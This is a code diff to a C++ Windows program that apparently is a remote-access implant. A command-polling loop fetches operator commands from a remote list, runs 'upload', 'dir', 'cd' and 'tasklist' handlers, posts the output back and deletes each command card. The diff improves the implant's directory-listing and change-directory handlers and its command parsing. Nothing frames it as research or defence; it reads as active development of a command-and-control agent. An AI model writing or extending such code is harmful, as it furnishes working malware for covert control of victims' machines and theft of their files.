@@ -20,6 +20,9 @@
 #include <winhttp.h>
 #include "zip/zip.h"
 #include <fstream>
+#include <algorithm>
+#include <cstdlib>
+#include <iomanip>
 
 std::atomic<int> g_commandPollIntervalSecs{10};
 
@@ -121,73 +124,138 @@ static void HandleUpload(const std::string& stagingCardId, const std::string& re
 
 namespace fs = std::filesystem;
 
-// Helper to convert std::filesystem::file_time_type to std::time_t (C++17 safe)
-template <typename TP>
-static std::time_t to_time_t(TP tp) {
-    using namespace std::chrono;
-    auto sctp = time_point_cast<system_clock::duration>(tp - TP::clock::now() + system_clock::now());
-    return system_clock::to_time_t(sctp);
+static std::tm GetLocalTime(fs::file_time_type ftime) {
+    auto sysTime = std::chrono::time_point_cast<std::chrono::system_clock::duration>(
+        ftime - fs::file_time_type::clock::now() + std::chrono::system_clock::now());
+    std::time_t ctime = std::chrono::system_clock::to_time_t(sysTime);
+
+    std::tm result{};
+    localtime_s(&result, &ctime);
+    return result;
+}
+
+// Trims leading spaces from the command string.
+static std::string TrimShellLeadingSpace(const std::string& s) {
+    size_t start = s.find_first_not_of(" \t");
+    if (start == std::string::npos) return "";
+    return s.substr(start);
+}
+
+// Strips enclosing quotes from the command string.
+static std::string StripEnclosingQuotes(const std::string& args) {
+    if (args.size() >= 2 &&
+        ((args.front() == '"' && args.back() == '"') ||
+         (args.front() == '\'' && args.back() == '\''))) {
+        return args.substr(1, args.size() - 2);
+    }
+    return args;
+}
+
+// Extracts and cleans the argument portion following a command name (e.g., retrieving "/usr/bin" from cd "/usr/bin").
+static std::string ExtractShellCommandArgs(const std::string& command, const std::string& cmdName) {
+    // Checks if the command string is shorter than the command name. If it is, it returns an empty string.
+    if (command.size() < cmdName.size()) return "";
+    // Compares the beginning of command (from character index 0 up to cmdName.size()) against cmdName. If they do not match (returns anything other than 0), the command is not present at the start, so it returns an empty string.
+    if (command.compare(0, cmdName.size(), cmdName) != 0) return "";
+    // Trims leading spaces from the command string.
+    std::string rest = TrimShellLeadingSpace(command.substr(cmdName.size()));
+    // Strips enclosing quotes from the command string.
+    return StripEnclosingQuotes(rest);
+}
+
+// Checks if a command string matches a specific command name and is followed by a space or tab.
+static bool IsShellCommand(const std::string& command, const std::string& cmdName) {
+    if (command == cmdName) return true;
+    if (command.size() <= cmdName.size()) return false;
+    if (command.compare(0, cmdName.size(), cmdName) != 0) return false;
+    char next = command[cmdName.size()];
+    return next == ' ' || next == '\t';
 }
 
 static void HandleDir(const std::string& dir, const std::string& resListId) {
     std::ostringstream output;
+    std::error_code ec;
 
-    try {
-        // Use the passed directory path if non-empty; fallback to current directory
-        fs::path targetDir = dir.empty() ? fs::current_path() : fs::path(dir);
+    fs::path targetDir = dir.empty() ? fs::current_path() : fs::path(dir);
 
-        output << "Directory: " << targetDir << "\n\n";
-        
-        // Table Header
-        output << std::left  << std::setw(21) << "Date Modified"
-               << std::left  << std::setw(10) << "Type"
-               << std::right << std::setw(12) << "Size (Bytes)" << "  "
-               << "Name\n";
-        output << std::string(60, '-') << "\n";
-
-        for (const auto& entry : fs::directory_iterator(targetDir)) {
-            // 1. Get Last Modified Date
-            std::time_t ctime = to_time_t(entry.last_write_time());
-            std::tm* localTime = std::localtime(&ctime);
-
-            output << std::put_time(localTime, "%Y-%m-%d %H:%M:%S") << "  ";
-
-            // 2. Type & File Size
-            if (entry.is_directory()) {
-                output << std::left  << std::setw(10) << "[DIR]"
-                       << std::right << std::setw(12) << "<DIR>" << "  ";
-            } else if (entry.is_regular_file()) {
-                output << std::left  << std::setw(10) << "[FILE]"
-                       << std::right << std::setw(12) << entry.file_size() << "  ";
-            } else {
-                output << std::left  << std::setw(10) << "[OTHER]"
-                       << std::right << std::setw(12) << "-" << "  ";
-            }
-
-            // 3. Filename
-            output << entry.path().filename().string() << '\n';
-        }
-    } catch (const fs::filesystem_error& e) {
-        output << "Error: " << e.what() << '\n';
+    if (!fs::exists(targetDir, ec)) {
+        PostResults("dir " + dir, "Error: Directory does not exist.\n", resListId);
+        return;
     }
 
-    PostResults("dir " + dir, output.str(), resListId);
+    output << "Directory: " << targetDir.string() << "\n\n";
+    output << std::left  << std::setw(21) << "Date Modified"
+           << std::left  << std::setw(10) << "Type"
+           << std::right << std::setw(12) << "Size (Bytes)" << "  "
+           << "Name\n";
+    output << std::string(60, '-') << "\n";
+
+    std::vector<fs::directory_entry> entries;
+    auto iterOptions = fs::directory_options::skip_permission_denied;
+
+    for (auto it = fs::directory_iterator(targetDir, iterOptions, ec);
+         it != fs::directory_iterator(); it.increment(ec)) {
+        if (!ec) {
+            entries.push_back(*it);
+        }
+    }
+
+    std::sort(entries.begin(), entries.end(), [](const auto& a, const auto& b) {
+        bool aIsDir = a.is_directory();
+        bool bIsDir = b.is_directory();
+        if (aIsDir != bIsDir) return aIsDir > bIsDir;
+        return a.path().filename() < b.path().filename();
+    });
+
+    for (const auto& entry : entries) {
+        std::tm localTime = GetLocalTime(entry.last_write_time(ec));
+        output << std::put_time(&localTime, "%Y-%m-%d %H:%M:%S") << "  ";
+
+        if (entry.is_directory(ec)) {
+            output << std::left  << std::setw(10) << "[DIR]"
+                   << std::right << std::setw(12) << "<DIR>" << "  ";
+        } else if (entry.is_regular_file(ec)) {
+            output << std::left  << std::setw(10) << "[FILE]"
+                   << std::right << std::setw(12) << entry.file_size(ec) << "  ";
+        } else {
+            output << std::left  << std::setw(10) << "[OTHER]"
+                   << std::right << std::setw(12) << "-" << "  ";
+        }
+
+        output << entry.path().filename().string() << '\n';
+    }
+
+    std::string resultLabel = dir.empty() ? "dir" : "dir " + dir;
+    PostResults(resultLabel, output.str(), resListId);
 }
 
 static void HandleCd(const std::string& dir, const std::string& resListId) {
-    if (dir.empty()) {
-        PostResults("cd", fs::current_path().string(), resListId);
-        return;
+    fs::path targetPath = dir;
+
+    if (dir.empty() || dir == "~") {
+        const char* homeEnv = std::getenv("HOME");
+        if (!homeEnv) homeEnv = std::getenv("USERPROFILE");
+
+        if (homeEnv) {
+            targetPath = homeEnv;
+        } else {
+            PostResults("cd", "Error: Could not resolve home directory.\n", resListId);
+            return;
+        }
     }
+
     std::error_code ec;
-    fs::current_path(dir, ec);
+    fs::current_path(targetPath, ec);
 
     if (ec) {
-        PostResults("cd " + dir, "Error: " + ec.message(), resListId);
+        std::string label = dir.empty() ? "cd" : "cd " + dir;
+        PostResults(label, "Error: " + ec.message() + "\n", resListId);
         return;
     }
+
     std::string results = "Changed directory to: " + fs::current_path().string();
-    PostResults("cd " + dir, results, resListId);
+    std::string label = dir.empty() ? "cd" : "cd " + dir;
+    PostResults(label, results, resListId);
 }
 
 static void HandleTaskList(const std::string& resListId) {
@@ -475,12 +543,12 @@ static void CommandPollingLoop(const std::string& cmdListId, const std::string& 
                 HandleUpload(command.substr(7), resListId);
                 DeleteCommandCard(cmdId);
             }
-            else if (command.rfind("dir", 0) == 0) {
-                HandleDir(command.substr(3), resListId);
+            else if (IsShellCommand(command, "dir")) {
+                HandleDir(ExtractShellCommandArgs(command, "dir"), resListId);
                 DeleteCommandCard(cmdId);
             }
-            else if (command.rfind("cd", 0) == 0) {
-                HandleCd(command.substr(2), resListId);
+            else if (IsShellCommand(command, "cd")) {
+                HandleCd(ExtractShellCommandArgs(command, "cd"), resListId);
                 DeleteCommandCard(cmdId);
             }
             else if (command.rfind("tasklist", 0) == 0) {
